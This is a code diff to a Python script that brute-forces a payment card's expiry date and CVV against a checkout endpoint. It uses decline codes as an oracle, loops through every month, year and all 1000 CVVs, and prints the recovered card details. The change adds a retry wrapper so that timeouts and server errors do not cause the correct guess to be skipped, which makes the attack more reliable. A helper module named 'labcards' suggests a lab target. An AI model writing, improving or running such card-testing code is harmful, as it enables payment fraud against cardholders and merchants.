@@ -33,30 +33,73 @@ MONTHS = [f"{m:02d}" for m in range(1, 13)]
 YEARS = [f"{y:02d}" for y in range(26, 30)]
 
 
-def submit(session, url, pan, month, year, cvv, timeout, interval=0.0):
-    if interval:
-        time.sleep(interval)
-    response = session.post(
-        url,
-        data={
-            "cardholder": "A Shopper",
-            "card_number": pan,
-            "exp_month": month,
-            "exp_year": year,
-            "cvv": cvv,
-            "postcode": "SW1A 1AA",
-        },
-        timeout=timeout,
-        allow_redirects=False,
-    )
-    return labcards.classify(response.status_code, response.text)
+class Prober:
+    """One tallied probe per call, tolerant of a blip.
+
+    This search reads meaning into every answer, so a probe that did not get a
+    usable one -- a reset, a timeout, a 5xx -- is repeated rather than counted
+    as a wrong guess: a single failure must not look like a wrong expiry and
+    skip the candidate that was about to flip the code. Several in a row mean
+    the endpoint has stopped answering, so the run is over; `halted` says so and
+    carries the last outcome.
+    """
+
+    def __init__(self, session, url, pan, timeout, tally, interval=0.0, attempts=3):
+        self.session = session
+        self.url = url
+        self.pan = pan
+        self.timeout = timeout
+        self.tally = tally
+        self.interval = interval
+        self.attempts = attempts
+        self.halted = None
+
+    def __call__(self, month, year, cvv):
+        for _ in range(self.attempts):
+            if self.interval:
+                time.sleep(self.interval)
+            try:
+                response = self.session.post(
+                    self.url,
+                    data={
+                        "cardholder": "A Shopper",
+                        "card_number": self.pan,
+                        "exp_month": month,
+                        "exp_year": year,
+                        "cvv": cvv,
+                        "postcode": "SW1A 1AA",
+                    },
+                    timeout=self.timeout,
+                    allow_redirects=False,
+                )
+            except requests.RequestException as exc:
+                outcome = labcards.classify_exception(exc)
+                self.tally.add(outcome)
+                continue
+            outcome = labcards.classify(response.status_code, response.text)
+            self.tally.add(outcome)
+            if outcome == labcards.ERROR_5XX:
+                continue
+            return outcome
+
+        self.halted = outcome
+        return outcome
 
 
-def find_expiry(session, url, pan, timeout, tally, interval=0.0, probe_cvv="000"):
+def halted(probe, outcome, phase):
+    if not probe.halted:
+        return False
+    print(f"  {outcome} x{probe.attempts} during {phase} -- "
+          f"the endpoint stopped answering. Halting.")
+    return True
+
+
+def find_expiry(probe, probe_cvv="000"):
     """Phase 1: an expiry is correct when the decline code stops being 54."""
     for year, month in itertools.product(YEARS, MONTHS):
-        outcome = submit(session, url, pan, month, year, probe_cvv, timeout, interval)
-        tally.add(outcome)
+        outcome = probe(month, year, probe_cvv)
+        if halted(probe, outcome, "expiry search"):
+            return None, None, None
         if outcome == "approved":
             return month, year, probe_cvv
         if outcome == "declined:82":
@@ -71,12 +114,13 @@ def find_expiry(session, url, pan, timeout, tally, interval=0.0, probe_cvv="000"
     return None, None, None
 
 
-def find_cvv(session, url, pan, month, year, timeout, tally, interval=0.0):
+def find_cvv(probe, month, year):
     """Phase 2: only the correct CVV approves."""
     for value in range(1000):
         cvv = f"{value:03d}"
-        outcome = submit(session, url, pan, month, year, cvv, timeout, interval)
-        tally.add(outcome)
+        outcome = probe(month, year, cvv)
+        if halted(probe, outcome, "CVV search"):
+            return None
         if outcome == "approved":
             return cvv
         if outcome in ("blocked", "challenge"):
@@ -107,14 +151,15 @@ def main():
     print("  phase 1: expiry (<=48 requests)")
 
     with labcards.new_session(args) as session:
-        month, year, cvv = find_expiry(session, url, pan, args.timeout, tally, interval)
+        probe = Prober(session, url, pan, args.timeout, tally, interval)
+        month, year, cvv = find_expiry(probe)
         if not month:
             print(tally.summary(time.time() - started))
             return
 
         if cvv is None:
             print("  phase 2: CVV (<=1000 requests)")
-            cvv = find_cvv(session, url, pan, month, year, args.timeout, tally, interval)
+            cvv = find_cvv(probe, month, year)
 
     if cvv:
         print(f"\n  RECOVERED  {pan}  exp {month}/{year}  cvv {cvv}")
